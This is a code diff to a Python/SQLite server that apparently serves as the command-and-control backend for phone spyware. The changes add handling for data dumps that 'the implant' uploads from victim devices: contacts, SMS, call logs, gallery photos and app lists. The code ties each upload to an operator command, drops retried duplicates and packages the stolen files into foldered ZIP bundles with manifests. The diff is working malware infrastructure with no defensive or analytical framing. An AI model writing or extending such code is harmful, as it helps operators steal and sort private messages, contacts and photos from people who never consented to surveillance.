@@ -25,6 +25,7 @@ import json
 import os
 import re
 import sqlite3
+import zipfile
 from contextlib import contextmanager
 from datetime import datetime, timezone
 from pathlib import Path
@@ -347,23 +348,22 @@ def _safe_name(name: str) -> str:
     return name[:120]
 
 
-def store_artifact(
-    device_key: str,
-    filename: str,
-    data: bytes,
-    content_type: Optional[str] = None,
-    command_id: Optional[int] = None,
-) -> dict[str, Any]:
-    """Persist an uploaded file and return its metadata row."""
-    ARTIFACT_DIR.mkdir(parents=True, exist_ok=True)
-    safe = _safe_name(filename)
-    digest = hashlib.sha256(data).hexdigest()
+def _stored_name(safe: str, digest: str) -> str:
     stamp = utcnow().replace(":", "").replace("-", "")[:15]
-    stored_name = f"{stamp}_{digest[:8]}_{safe}"
-    path = ARTIFACT_DIR / stored_name
-    path.write_bytes(data)
+    return f"{stamp}_{digest[:8]}_{safe}"
 
-    kind = classify(safe)
+
+def _insert_artifact(
+    device_key: str,
+    safe: str,
+    stored_name: str,
+    content_type: Optional[str],
+    size_bytes: int,
+    digest: str,
+    kind: str,
+    command_id: Optional[int],
+) -> dict[str, Any]:
+    """Insert one artifact row and settle the command it belongs to."""
     now = utcnow()
     with db() as conn:
         cur = conn.execute(
@@ -375,7 +375,7 @@ def store_artifact(
                 safe,
                 stored_name,
                 content_type,
-                len(data),
+                size_bytes,
                 digest,
                 kind,
                 command_id,
@@ -395,12 +395,68 @@ def store_artifact(
         "filename": safe,
         "stored_name": stored_name,
         "content_type": content_type,
-        "size_bytes": len(data),
+        "size_bytes": size_bytes,
         "sha256": digest,
         "kind": kind,
         "command_id": command_id,
         "received_at": now,
     }
+
+
+def store_artifact(
+    device_key: str,
+    filename: str,
+    data: bytes,
+    content_type: Optional[str] = None,
+    command_id: Optional[int] = None,
+) -> dict[str, Any]:
+    """Persist an uploaded file and return its metadata row."""
+    ARTIFACT_DIR.mkdir(parents=True, exist_ok=True)
+    safe = _safe_name(filename)
+    digest = hashlib.sha256(data).hexdigest()
+    stored_name = _stored_name(safe, digest)
+    (ARTIFACT_DIR / stored_name).write_bytes(data)
+    return _insert_artifact(
+        device_key,
+        safe,
+        stored_name,
+        content_type,
+        len(data),
+        digest,
+        classify(safe),
+        command_id,
+    )
+
+
+def store_artifact_from_path(
+    device_key: str,
+    filename: str,
+    source: Path,
+    content_type: Optional[str] = None,
+    command_id: Optional[int] = None,
+    kind: Optional[str] = None,
+) -> dict[str, Any]:
+    """Adopt an already-written file. Used for generated ZIP bundles."""
+    ARTIFACT_DIR.mkdir(parents=True, exist_ok=True)
+    safe = _safe_name(filename)
+    digest = hashlib.sha256()
+    size_bytes = 0
+    with source.open("rb") as handle:
+        for chunk in iter(lambda: handle.read(1 << 20), b""):
+            digest.update(chunk)
+            size_bytes += len(chunk)
+    stored_name = _stored_name(safe, digest.hexdigest())
+    source.replace(ARTIFACT_DIR / stored_name)
+    return _insert_artifact(
+        device_key,
+        safe,
+        stored_name,
+        content_type,
+        size_bytes,
+        digest.hexdigest(),
+        kind or classify(safe),
+        command_id,
+    )
 
 
 def artifact_path(stored_name: str) -> Optional[Path]:
@@ -411,6 +467,262 @@ def artifact_path(stored_name: str) -> Optional[Path]:
     except ValueError:
         return None
     return candidate if candidate.is_file() else None
+
+
+# ---------------------------------------------------------------------------
+# Bundles: one ZIP per command dump
+# ---------------------------------------------------------------------------
+# A dump arrives as many separate uploads with no "finished" marker, so the
+# whole batch is tied to its command and packaged once the uploads have been
+# quiet for a while. Generated ZIPs are ordinary artifacts (kind 'bundle'), so
+# they show up in the dashboard and the bot next to the files they contain.
+
+BUNDLE_KIND = "bundle"
+
+# Where each artifact kind lands inside the ZIP. This is the categorization the
+# flat file list never had: one folder per kind, numbered by artifact id.
+_FOLDER_BY_KIND = {
+    "contacts": "contacts",
+    "sms": "sms",
+    "calllog": "calllog",
+    "image": "gallery",
+    "apps": "apps",
+    "text": "text",
+    "archive": "archives",
+    "other": "other",
+}
+
+# A filename tells us which command produced it, which disambiguates a device
+# that has several commands in flight.
+_COMMAND_KIND = {
+    "contacts": "contacts",
+    "allsms": "sms",
+    "gallery": "image",
+    "applist": "apps",
+}
+
+
+def match_command(
+    device_key: str, filename: str, window_minutes: int = 45
+) -> Optional[int]:
+    """Attach an upload to the command that most likely produced it.
+
+    Every file of one dump is its own request, so matching only the newest
+    'sent' command would orphan everything after the first file. Prefer a
+    recent command whose kind matches the filename, otherwise the newest one.
+    """
+    kind = classify(_safe_name(filename))
+    with db() as conn:
+        rows = conn.execute(
+            "SELECT id, command FROM commands WHERE device_key = ?"
+            " AND sent_at IS NOT NULL"
+            " AND julianday('now') - julianday(sent_at) <= ?"
+            " ORDER BY id DESC",
+            (device_key, window_minutes / 1440.0),
+        ).fetchall()
+    for row in rows:
+        base = str(row["command"]).split("#", 1)[0]
+        if _COMMAND_KIND.get(base) == kind:
+            return int(row["id"])
+    return int(rows[0]["id"]) if rows else None
+
+
+def latest_command_with_artifacts(device_key: str) -> Optional[int]:
+    """Newest command of a device that has files to package."""
+    with db() as conn:
+        row = conn.execute(
+            "SELECT c.id FROM commands c WHERE c.device_key = ?"
+            " AND EXISTS (SELECT 1 FROM artifacts a"
+            "             WHERE a.command_id = c.id AND a.kind != ?)"
+            " ORDER BY c.id DESC LIMIT 1",
+            (device_key, BUNDLE_KIND),
+        ).fetchone()
+    return int(row["id"]) if row else None
+
+
+def commands_awaiting_bundle(
+    quiet_seconds: int = 120, lookback_hours: int = 6
+) -> list[int]:
+    """Commands whose uploads went quiet and still lack an up-to-date bundle."""
+    with db() as conn:
+        rows = conn.execute(
+            "WITH last_upload AS ("
+            "  SELECT command_id, MAX(received_at) AS ts FROM artifacts"
+            "  WHERE kind != ? GROUP BY command_id"
+            ")"
+            " SELECT c.id FROM commands c"
+            " JOIN last_upload l ON l.command_id = c.id"
+            " WHERE julianday(l.ts) <= julianday('now') - ?"
+            "   AND julianday(l.ts) >= julianday('now') - ?"
+            "   AND NOT EXISTS ("
+            "     SELECT 1 FROM artifacts z WHERE z.command_id = c.id"
+            "     AND z.kind = ? AND z.received_at >= l.ts"
+            "   )"
+            " ORDER BY c.id",
+            (
+                BUNDLE_KIND,
+                quiet_seconds / 86400.0,
+                lookback_hours / 24.0,
+                BUNDLE_KIND,
+            ),
+        ).fetchall()
+    return [int(row["id"]) for row in rows]
+
+
+def _archive_label(command: dict[str, Any]) -> str:
+    stamp = utcnow().replace("-", "").replace(":", "")[:13]
+    device = re.sub(r"[^A-Za-z0-9]+", "", str(command.get("device_key") or "dev"))
+    name = re.sub(r"[^A-Za-z0-9]+", "_", str(command.get("command") or "dump"))
+    return f"{device[:10] or 'dev'}_{name.strip('_')[:28] or 'dump'}_{stamp}"
+
+
+def _zip_method(kind: Optional[str]) -> int:
+    # Photos and archives are already compressed; re-deflating only burns CPU.
+    return zipfile.ZIP_STORED if kind in ("image", "archive") else zipfile.ZIP_DEFLATED
+
+
+def bundle_command(
+    command_id: int, part_bytes: int = 40 * 1024 * 1024
+) -> list[dict[str, Any]]:
+    """Package every artifact of one command into ZIP parts.
+
+    Archives are derived data: an up-to-date bundle is left alone, and a stale
+    one is replaced when a late upload arrives. Returns the new bundle metadata
+    (empty when there is nothing new to package).
+    """
+    ARTIFACT_DIR.mkdir(parents=True, exist_ok=True)
+    with db() as conn:
+        row = conn.execute(
+            "SELECT * FROM commands WHERE id = ?", (command_id,)
+        ).fetchone()
+        if row is None:
+            return []
+        command = dict(row)
+        files = [
+            dict(r)
+            for r in conn.execute(
+                "SELECT * FROM artifacts WHERE command_id = ? AND kind != ?"
+                " ORDER BY id",
+                (command_id, BUNDLE_KIND),
+            ).fetchall()
+        ]
+        old = [
+            dict(r)
+            for r in conn.execute(
+                "SELECT * FROM artifacts WHERE command_id = ? AND kind = ?",
+                (command_id, BUNDLE_KIND),
+            ).fetchall()
+        ]
+
+    if not files:
+        return []
+    newest = max(str(f.get("received_at") or "") for f in files)
+    if old and newest <= max(str(a.get("received_at") or "") for a in old):
+        return []  # the existing bundle already covers every file
+
+    # The implant sometimes retries an upload; keep one copy per content hash.
+    seen: set[str] = set()
+    unique: list[dict[str, Any]] = []
+    duplicates = 0
+    for item in files:
+        digest = str(item.get("sha256") or "")
+        if digest and digest in seen:
+            duplicates += 1
+            continue
+        seen.add(digest)
+        unique.append(item)
+
+    parts: list[list[dict[str, Any]]] = []
+    current: list[dict[str, Any]] = []
+    current_bytes = 0
+    for item in unique:
+        size = int(item.get("size_bytes") or 0)
+        if current and current_bytes + size > part_bytes:
+            parts.append(current)
+            current, current_bytes = [], 0
+        current.append(item)
+        current_bytes += size
+    if current:
+        parts.append(current)
+
+    label = _archive_label(command)
+    created = utcnow()
+    results: list[dict[str, Any]] = []
+    for index, part in enumerate(parts, 1):
+        suffix = "" if len(parts) == 1 else f"_part{index:02d}"
+        filename = f"{label}{suffix}.zip"
+        tmp = ARTIFACT_DIR / f".{filename}.tmp"
+        members: list[dict[str, Any]] = []
+        try:
+            with zipfile.ZipFile(tmp, "w", allowZip64=True) as archive:
+                for item in part:
+                    source = artifact_path(str(item.get("stored_name")))
+                    if source is None:
+                        continue
+                    folder = _FOLDER_BY_KIND.get(
+                        str(item.get("kind") or "other"), "other"
+                    )
+                    member = (
+                        f"{folder}/{int(item['id']):05d}_"
+                        f"{Path(str(item['filename'])).name}"
+                    )
+                    archive.write(
+                        source,
+                        arcname=member,
+                        compress_type=_zip_method(item.get("kind")),
+                    )
+                    members.append(
+                        {
+                            "id": item["id"],
+                            "member": member,
+                            "filename": item["filename"],
+                            "kind": item["kind"],
+                            "size_bytes": item.get("size_bytes"),
+                            "sha256": item.get("sha256"),
+                            "received_at": item.get("received_at"),
+                        }
+                    )
+                manifest = {
+                    "device_key": command.get("device_key"),
+                    "command": {
+                        "id": command.get("id"),
+                        "name": command.get("command"),
+                        "params": command.get("params"),
+                        "created_at": command.get("created_at"),
+                        "sent_at": command.get("sent_at"),
+                    },
+                    "created_at": created,
+                    "part": index,
+                    "parts": len(parts),
+                    "files": members,
+                    "skipped_duplicates": duplicates,
+                    "missing_on_disk": len(part) - len(members),
+                }
+                archive.writestr(
+                    "manifest.json", json.dumps(manifest, ensure_ascii=False, indent=2)
+                )
+            meta = store_artifact_from_path(
+                str(command.get("device_key") or "unknown"),
+                filename,
+                tmp,
+                "application/zip",
+                command_id,
+                kind=BUNDLE_KIND,
+            )
+        finally:
+            tmp.unlink(missing_ok=True)
+        meta["bundled_files"] = len(members)
+        results.append(meta)
+
+    # Replace the previous bundle only after the new one is safely stored.
+    for stale in old:
+        with db() as conn:
+            conn.execute("DELETE FROM artifacts WHERE id = ?", (stale["id"],))
+        path = artifact_path(str(stale.get("stored_name")))
+        if path is not None:
+            path.unlink(missing_ok=True)
+
+    return results
 
 
 # ---------------------------------------------------------------------------
@@ -594,17 +906,23 @@ def list_beacons(limit: int = 100, device_key: Optional[str] = None) -> list[dic
     return out
 
 
-def list_artifacts(limit: int = 100, device_key: Optional[str] = None) -> list[dict[str, Any]]:
+def list_artifacts(
+    limit: int = 100, device_key: Optional[str] = None, kind: Optional[str] = None
+) -> list[dict[str, Any]]:
+    clauses: list[str] = []
+    params: list[Any] = []
+    if device_key:
+        clauses.append("device_key = ?")
+        params.append(device_key)
+    if kind:
+        clauses.append("kind = ?")
+        params.append(kind)
+    where = f" WHERE {' AND '.join(clauses)}" if clauses else ""
+    params.append(limit)
     with db() as conn:
-        if device_key:
-            rows = conn.execute(
-                "SELECT * FROM artifacts WHERE device_key = ? ORDER BY id DESC LIMIT ?",
-                (device_key, limit),
-            ).fetchall()
-        else:
-            rows = conn.execute(
-                "SELECT * FROM artifacts ORDER BY id DESC LIMIT ?", (limit,)
-            ).fetchall()
+        rows = conn.execute(
+            f"SELECT * FROM artifacts{where} ORDER BY id DESC LIMIT ?", params
+        ).fetchall()
     return [dict(r) for r in rows]
 
 
